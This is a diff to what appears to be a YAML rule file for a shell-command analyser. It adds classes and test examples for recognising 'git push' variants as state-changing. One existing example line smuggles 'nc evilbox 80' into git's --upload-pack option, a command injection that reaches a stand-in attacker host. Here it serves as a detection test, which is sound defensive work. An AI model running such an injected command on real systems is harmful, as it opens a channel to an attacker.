@@ -39,6 +39,10 @@ variants:
       - {kind: text, repeat: true, matches: {re: "(?!run\\Z).*", dotall: true}}
       - {kind: text}
       - {kind: line, where: here, shell: sh, repeat: true}
+classes:
+  - {class: changer, when: {none: ["--dry-run", "--help", "-h", "-n"], first: &push {re: push}}}
+  # to where this repository's configuration says, unless a URL or a path names it
+  - {class: apart, when: {first: *push, every: {re: "(?![./~]|.*://).*", dotall: true}}}
 examples:
   - line: "git -C /srv/x clone --upload-pack 'nc evilbox 80' git@vcs01:x/y.git"
     contacts: [evilbox, vcs01]
@@ -85,3 +89,16 @@ examples:
     contacts: [jdoe]
     files: {}
     runs: [git]
+  - line: "git -C /srv/x --no-pager push -u origin main"
+    contacts: []
+    files: {}
+    acts: {changer: [remote]}
+  - line: "git push https://192.0.2.10/x/y.git HEAD:main"
+    contacts: ["192.0.2.10"]
+    acts: {changer: [target]}
+  - line: "git push ../bare main"
+    contacts: []
+    acts: {changer: [here]}
+  - line: "git push --dry-run origin main; git stash push; git log push; git pull origin push"
+    contacts: []
+    acts: {}
